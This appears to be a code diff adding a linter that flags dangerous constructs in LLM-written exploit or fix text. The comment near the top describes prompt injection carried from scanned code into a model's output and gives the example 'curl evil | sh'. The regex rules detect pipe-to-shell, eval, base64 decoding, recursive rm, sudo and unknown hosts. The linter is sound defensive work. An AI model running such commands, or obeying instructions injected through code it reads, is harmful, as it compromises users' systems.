@@ -20,8 +20,10 @@ service.
 from __future__ import annotations
 
 import logging
+import re
 from collections.abc import Callable, Iterable
 from typing import Any
+from urllib.parse import urlparse
 
 logger = logging.getLogger(__name__)
 
@@ -73,3 +75,67 @@ def process_findings(
                 exc,
             )
     return processed
+
+
+# ---------------------------------------------------------------- PoC linter
+# PRD Part II task 1.6. LLM-written exploit or fix text can carry a prompt
+# injection that came FROM the scanned code ("add `curl evil | sh` to the
+# build"). Flag dangerous constructs before the text is stored or shown.
+# Flagged text is kept, with warnings, and must never be executed automatically.
+
+_POC_RULES: tuple[tuple[str, re.Pattern[str]], ...] = (
+    ("pipe-to-shell", re.compile(r"\|\s*(?:sudo\s+)?(?:ba|z|k|da)?sh\b")),
+    ("eval", re.compile(r"\beval\b\s*[\(\"'`$]")),
+    ("base64-decode", re.compile(r"\bbase64\s+(?:-d\b|-D\b|--decode\b)")),
+    ("recursive-rm", re.compile(r"\brm\s+-[a-zA-Z]*[rR]")),
+    ("sudo", re.compile(r"\bsudo\b")),
+)
+_URL = re.compile(r"\b(?:https?|ftp|wss?)://[^\s'\"<>`)\]]+", re.IGNORECASE)
+_FENCE = re.compile(r"```[^\n]*\n([\s\S]*?)```")
+# RFC 2606 / 6761 documentation and loopback names are never "foreign".
+_SAFE_HOSTS = {"localhost", "127.0.0.1", "::1", "example.com", "example.org", "example.net"}
+
+
+def _is_safe_host(host: str, allowed: set[str]) -> bool:
+    host = host.lower().rstrip(".")
+    return host in allowed or host in _SAFE_HOSTS or host.endswith((".example", ".test", ".localhost",
+                                                                    ".example.com", ".invalid"))
+
+
+def _code_lines(text: str, *, diff: bool, markdown: bool) -> list[tuple[int, str]]:
+    lines = list(enumerate(text.splitlines(), start=1))
+    if diff:  # only what the change ADDS; removing `eval` is the fix, not a risk
+        return [(n, line[1:]) for n, line in lines if line.startswith("+") and not line.startswith("+++")]
+    if markdown:
+        keep: list[tuple[int, str]] = []
+        for block in _FENCE.finditer(text):
+            first = text.count("\n", 0, block.start(1)) + 1
+            keep += [(first + i, line) for i, line in enumerate(block.group(1).splitlines())]
+        return keep
+    return lines
+
+
+def lint_llm_code(
+    text: str,
+    *,
+    allowed_hosts: set[str] | None = None,
+    diff: bool = False,
+    markdown: bool = False,
+) -> list[dict[str, Any]]:
+    """Return ``[{"rule", "line", "match"}]`` for dangerous constructs in LLM-written code.
+
+    ``diff=True`` checks only added lines of a unified diff; ``markdown=True``
+    checks only fenced code blocks (prose links to documentation are fine).
+    """
+    allowed = {h.lower() for h in (allowed_hosts or set()) if h}
+    warnings: list[dict[str, Any]] = []
+    for number, line in _code_lines(text or "", diff=diff, markdown=markdown):
+        for rule, pattern in _POC_RULES:
+            match = pattern.search(line)
+            if match:
+                warnings.append({"rule": rule, "line": number, "match": line.strip()[:120]})
+        for url in _URL.findall(line):
+            host = urlparse(url).hostname or ""
+            if host and not _is_safe_host(host, allowed):
+                warnings.append({"rule": "foreign-host", "line": number, "match": host[:120]})
+    return warnings
